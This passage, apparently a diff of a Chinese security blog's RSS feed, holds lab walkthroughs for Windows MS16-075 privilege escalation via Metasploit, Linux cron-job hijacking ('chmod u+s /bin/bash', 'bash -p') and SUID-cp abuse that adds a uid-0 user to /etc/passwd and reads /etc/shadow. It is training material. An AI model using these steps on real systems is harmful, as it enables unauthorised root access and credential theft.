+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use incognito
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-08e7e7c027bc.webp">
+        <img src="/images/security/sec-08e7e7c027bc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 27"
+             
+             loading="lazy" decoding="async" width="573" height="63"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看当前用户拥有的Token令牌，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">list_tokens -u
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dd00a2faa670.webp">
+        <img src="/images/security/sec-dd00a2faa670.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 28"
+             
+             loading="lazy" decoding="async" width="1137" height="319"/>
+    </a>
+</div>
+</p>
+<p>使用background命令，使session ID 1会话在后台运行，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-318e28307efe.webp">
+        <img src="/images/security/sec-318e28307efe.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 29"
+             
+             loading="lazy" decoding="async" width="591" height="106"/>
+    </a>
+</div>
+</p>
+<h4 id="3ms16-075漏洞利用提权">（3）ms16-075漏洞利用提权</h4><p>使用search命令搜索ms16-075，可以发现其中包含一个内容为“exploit/windows/local/ms16_075_reflection_juicy”的攻击模块，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e67333b77c83.webp">
+        <img src="/images/security/sec-e67333b77c83.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 30"
+             
+             loading="lazy" decoding="async" width="1440" height="275"/>
+    </a>
+</div>
+</p>
+<p>执行下述所给命令，使用use命令调用ms16_075漏洞利用模块，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/windows/local/ms16_075_reflection_juicy
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2aee5b551077.webp">
+        <img src="/images/security/sec-2aee5b551077.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 31"
+             
+             loading="lazy" decoding="async" width="1174" height="63"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，在【Required】列表示为必填项，而在本模块中必填项为【SESSION】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f78923c8108a.webp">
+        <img src="/images/security/sec-f78923c8108a.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 32"
+             
+             loading="lazy" decoding="async" width="1440" height="691"/>
+    </a>
+</div>
+</p>
+<p>执行下述所给命令，设置session ID为1，并验证参数配置结果，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set session 1
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f0c6037609cf.webp">
+        <img src="/images/security/sec-f0c6037609cf.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 33"
+             
+             loading="lazy" decoding="async" width="1440" height="762"/>
+    </a>
+</div>
+</p>
+<h4 id="4提权成功">（4）提权成功</h4><p>输入run命令并按下回车之后成功返回了一个session ID为2，漏洞利用成功，如下图所示。</p>
+<p>输入getuid命令，查看session ID为2的当前用户身份是【NT AUTHORITY\SYSTEM】，则表示当前用户权限为SYSTEM最高权限，如下图所示。</p>
+<p>输入以下命令并按回车，使用Token令牌窃取插件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use incognito
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，查看session ID为2当前用户拥有的Token令牌，session ID为2和session ID为1各自返回出当前用户拥有的Token令牌是不同的，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">list_tokens -u
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，使用Meatasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Meatasploit模块进行提权。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>利用 Linux 计划任务提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8linux%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Wed, 26 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8linux%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1%E6%8F%90%E6%9D%83/</guid>
+      <description>通过查看计划任务发现每分钟使用root权限执行一次/tmp目录下的delfile.py脚本文件，通过修改计划任务中的文件进行提权。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过查看计划任务发现每分钟使用root权限执行一次/tmp目录下的del_file.py脚本文件，通过修改计划任务中的文件进行提权。</p>
+<h2 id="知识点">【知识点】</h2><p>计划任务</p>
+<h2 id="实验原理">【实验原理】</h2><p>定时任务（cron job）可以用来设置周期执行的命令，提权的原理为计划任务以root权限运行，计划任务中的脚本其他用户有写入的权限，或者脚本所属组为其他用户，则可以进行计划任务提权。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos7 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：ssh</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="利用 Linux 计划任务提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>能够通过Linux计划任务对目标网站服务器进行权限提升。</p>
+<h2 id="实验思路">【实验思路】</h2><p>1.查看Linux计划任务</p>
+<p>2.利用Linux计划任务进行提权</p>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1查看linux计划任务">1.查看Linux计划任务</h4><p>登录实验拓扑图左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Linux 计划任务提权：1.查看Linux计划任务 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在攻击机1-kali Linux终端中以下命令并按下回车，远程连接目标服务器的SSH，202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh admin@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7669787e38b0.webp">
+        <img src="/images/security/sec-7669787e38b0.webp"
+             alt="利用 Linux 计划任务提权：1.查看Linux计划任务 配图 3"
+             
+             loading="lazy" decoding="async" width="1096" height="288"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由单元4中的子任务4.2.2实验中得知202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。</p>
+</blockquote>
+<h4 id="3查看linux计划任务">（3）查看Linux计划任务</h4><p>输入以下命令并按回车，查看目标服务器计划任务信息。包含一个计划任务每分钟使用root权限执行一次/tmp目录下的del_file.py脚本文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cat /etc/crontab
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6513128d2d05.webp">
+        <img src="/images/security/sec-6513128d2d05.webp"
+             alt="利用 Linux 计划任务提权：（3）查看Linux计划任务 配图 4"
+             
+             loading="lazy" decoding="async" width="1219" height="495"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看/tmp/del_file.py文件权限，发现当前脚本文件无SUID权限，但拥有777权限，任何人都可以对其进行编辑修改，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al /tmp/del_file.py
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b98ed63fef8d.webp">
+        <img src="/images/security/sec-b98ed63fef8d.webp"
+             alt="利用 Linux 计划任务提权：（3）查看Linux计划任务 配图 5"
+             
+             loading="lazy" decoding="async" width="826" height="64"/>
+    </a>
+</div>
+</p>
+<h4 id="2利用linux计划任务进行提权">2.利用Linux计划任务进行提权</h4><p>使用cat命令查看/tmp/del_file.py文件，发现会调用rm系统指令，删除/home/backups_old目录下的所有文件，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6f373c254ead.webp">
+        <img src="/images/security/sec-6f373c254ead.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 6"
+             
+             loading="lazy" decoding="async" width="610" height="279"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用vim命令编辑/tmp/del_file.py文件，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-508219a31d2b.webp">
+        <img src="/images/security/sec-508219a31d2b.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 7"
+             
+             loading="lazy" decoding="async" width="567" height="79"/>
+    </a>
+</div>
+</p>
+<p>按【i】键启用编辑模式，并将【os.system(&lsquo;rm -r /home/backups_old &lsquo;)】代码中修改为【os.system(‘chmod u+s /bin/bash’)】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8695075dffe0.webp">
+        <img src="/images/security/sec-8695075dffe0.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 8"
+             
+             loading="lazy" decoding="async" width="565" height="253"/>
+    </a>
+</div>
+</p>
+<p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-89653d65c43f.webp">
+        <img src="/images/security/sec-89653d65c43f.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 9"
+             
+             loading="lazy" decoding="async" width="145" height="67"/>
+    </a>
+</div>
+</p>
+<p>完成计划任务内容变更，等待1分钟后，变更后的del_file.py脚本程序被执行，/bin/bash目录拥有SUID权限。输入以下命令并按回车，验证计划任务运行状态，可以发现修改后的脚本程序被成功执行，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al /bin/bash
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-768c9e89ea92.webp">
+        <img src="/images/security/sec-768c9e89ea92.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 10"
+             
+             loading="lazy" decoding="async" width="760" height="70"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8b16dad904bc.webp">
+        <img src="/images/security/sec-8b16dad904bc.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 11"
+             
+             loading="lazy" decoding="async" width="756" height="67"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，输入admin用户密码“admin@123”，即可以root权限打开一个bash shell，在新开的Shell中执行whoami，发现当前用户权限为root，，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sudo bash -p
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-74d10b8177fe.webp">
+        <img src="/images/security/sec-74d10b8177fe.webp"
+             alt="利用 Linux 计划任务提权：2.利用Linux计划任务进行提权 配图 12"
+             
+             loading="lazy" decoding="async" width="517" height="162"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，查看计划任务发现每分钟使用root权限执行一次/tmp目录下的del_file.py脚本文件，通过修改计划任务中的文件进行提权，满足实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>利用 Linux SUID 特性提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8linux-suid%E7%89%B9%E6%80%A7%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Fri, 21 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8linux-suid%E7%89%B9%E6%80%A7%E6%8F%90%E6%9D%83/</guid>
+      <description>通过使用查看具有SUID并可执行的文件，可是具有SUID权限的cp命令通过修改/etc/passwd文件，成功添加test用户具有root权限，了解并掌握SUID权限进行提权。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用查看具有SUID并可执行的文件，可是具有SUID权限的cp命令通过修改/etc/passwd文件，成功添加test用户具有root权限，了解并掌握SUID权限进行提权。</p>
+<h2 id="知识点">【知识点】</h2><p>SUID权限</p>
+<h2 id="实验原理">【实验原理】</h2><p>SUID（Set User ID）是一种在Linux和Unix系统中用于授权程序执行特权操作的机制。通常，当用户运行程序时，该程序以运行用户的权限来执行。但是，对于某些系统工具或需要特权操作的应用程序，为了确保其正常运行，可以设置SUID位，从而让程序在执行时以文件所有者的权限来运行，而不是运行它的用户的权限。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos7 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：ssh</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="利用 Linux SUID 特性提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.查找具有SUID权限可执行的文件
+2.利用具有SUID权限可执行的文件进行提权</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1查找具有suid权限可执行的文件">1.查找具有SUID权限可执行的文件</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入用户名密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="利用 Linux SUID 特性提权：（1）登录攻击机1-kali Linux 配图 2"
+             
+             loading="lazy" decoding="async" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="2ssh远程连接目标服务器">（2）ssh远程连接目标服务器</h4><p>登录实验拓扑中的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Linux SUID 特性提权：（2）ssh远程连接目标服务器 配图 3"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在攻击机1-kali Linux终端中以下命令并按下回车，远程连接目标服务器的SSH，202.1.10.57服务器ssh用户名为“admin”，密码为“admin@123”，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh admin@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7669787e38b0.webp">
+        <img src="/images/security/sec-7669787e38b0.webp"
+             alt="利用 Linux SUID 特性提权：（2）ssh远程连接目标服务器 配图 4"
+             
+             loading="lazy" decoding="async" width="1096" height="288"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由单元4中的子任务4.2.2实验中得知202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。</p>
+</blockquote>
+<h4 id="3查找具有suid权限可执行的文件">（3）查找具有SUID权限可执行的文件</h4><p>输入以下命令并按回车，查看/etc/shadow文件内容，发现访问权限被限制，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cat /etc/shadow
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bcb1351fe070.webp">
+        <img src="/images/security/sec-bcb1351fe070.webp"
+             alt="利用 Linux SUID 特性提权：（3）查找具有SUID权限可执行的文件 配图 5"
+             
+             loading="lazy" decoding="async" width="522" height="115"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，命令查找拥有SUID权限的程序，可看到cp命令具有【-rwsr-xr-x】，即目标服务器/usr/bin/cp目录包含SUID权限，cp命令所利用的权限为root权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find / -user root -perm -4000 -exec ls -ldb {} \;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fdc8c20e4a1a.webp">
+        <img src="/images/security/sec-fdc8c20e4a1a.webp"
+             alt="利用 Linux SUID 特性提权：（3）查找具有SUID权限可执行的文件 配图 6"
+             
+             loading="lazy" decoding="async" width="1248" height="621"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：以下为find命令参数详解：</p>
+<p>-user=指定用户为root；</p>
+<p>-perm=指定权限；</p>
+<p>-4000=指定查询具有SUID的权限；</p>
+<p>-exec ls -ldb=指定可执行的权限。</p>
+</blockquote>
+<p>执行下述所给命令，详细查询cp命令是否具备SUID权限。可以确定cp命令确实拥有SUID权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al /usr/bin/cp
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ce90e44adf52.webp">
+        <img src="/images/security/sec-ce90e44adf52.webp"
+             alt="利用 Linux SUID 特性提权：（3）查找具有SUID权限可执行的文件 配图 7"
+             
+             loading="lazy" decoding="async" width="784" height="102"/>
+    </a>
+</div>
+</p>
+<h3 id="2利用具有suid权限可执行的文件进行提权">2.利用具有SUID权限可执行的文件进行提权</h3><h4 id="1使用openssl生成新密码">（1）使用openssl生成新密码</h4><p>返回【攻击机1-kali Linux】虚拟机桌面，右键单击桌面空白处，再次打开一个新的终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Linux SUID 特性提权：（1）使用openssl生成新密码 配图 8"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>由于实验操作需要在目标服务器中加入一项用户信息，因此首先需要借助openssl工具生成一个临时用户密码。在终端窗口中执行下述所给命令，使用openssl程序临时生成一个新密码，并将所生成密码进行复制，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">openssl passwd -1 -salt 1!1@1# Com.1234
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-df1e274436f6.webp">
+        <img src="/images/security/sec-df1e274436f6.webp"
+             alt="利用 Linux SUID 特性提权：（1）使用openssl生成新密码 配图 9"
+             
+             loading="lazy" decoding="async" width="703" height="121"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：此处密码为随机密码，以实际为准。</p>
+<p>以下为openssl命令参数详解：</p>
+<p>passwd参数代表生成一个密码；</p>
+<p>-1代表使用MD5方式加密；</p>
+<p>-salt包含指定字符串附加加密后密文的密码。</p>
+</blockquote>
+<h4 id="2修改etcpasswd文件并成功提权">（2）修改/etc/passwd文件并成功提权</h4><p>执行下述所给出的命令，将目标服务器中/etc/passwd文件复制到当前admin用户目录下，并且使用ls命令验证是否成功复制到当前目录，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cp  /etc/passwd ./
+</span></span><span class="line"><span class="cl">ls
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c718bbdef110.webp">
+        <img src="/images/security/sec-c718bbdef110.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 10"
+             
+             loading="lazy" decoding="async" width="559" height="135"/>
+    </a>
+</div>
+</p>
+<p>将目标文件拷贝至本地后，需要对其进行编辑，添加恶意用户信息。执行下述所给命令，使用vim命令编辑admin用户当前的passwd文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vim ./passwd
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3d4d535271f9.webp">
+        <img src="/images/security/sec-3d4d535271f9.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 11"
+             
+             loading="lazy" decoding="async" width="469" height="70"/>
+    </a>
+</div>
+</p>
+<p>对/etc/passwd进行编辑添加相应的代码，按【i】键启用编辑模式，并在文件末尾处输入以下内容，其中<code>xxx</code>需替换为使用openssl生成的随机密码，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">test:xxx:0:0:root:/root:/bin/bash
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1dc357f2f225.webp">
+        <img src="/images/security/sec-1dc357f2f225.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 12"
+             
+             loading="lazy" decoding="async" width="970" height="148"/>
+    </a>
+</div>
+</p>
+<p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4db8829df27f.webp">
+        <img src="/images/security/sec-4db8829df27f.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 13"
+             
+             loading="lazy" decoding="async" width="1036" height="423"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用cp命令将修改后文件复制到/etc/passwd，以及tail /etc/passwd命令查看并验证文件恶意用户名信息添加状态，发现恶意用户名信息被成功添加，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cp   ./passwd /etc/passwd
+</span></span><span class="line"><span class="cl">tail /etc/passwd
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-17ee72ed7b73.webp">
+        <img src="/images/security/sec-17ee72ed7b73.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 14"
+             
+             loading="lazy" decoding="async" width="1002" height="370"/>
+    </a>
+</div>
+</p>
+<p>使用su命令切换为test用户，输入密码Com.1234，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e285e0fe1a21.webp">
+        <img src="/images/security/sec-e285e0fe1a21.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 15"
+             
+             loading="lazy" decoding="async" width="511" height="115"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看/etc/shadow文件内容，发现此时的用户身份变成了root用户，并且可以利用该用户身份权限查看/etc/passwd文件信息，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cat /etc/shadow
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bab1d6beb3b6.webp">
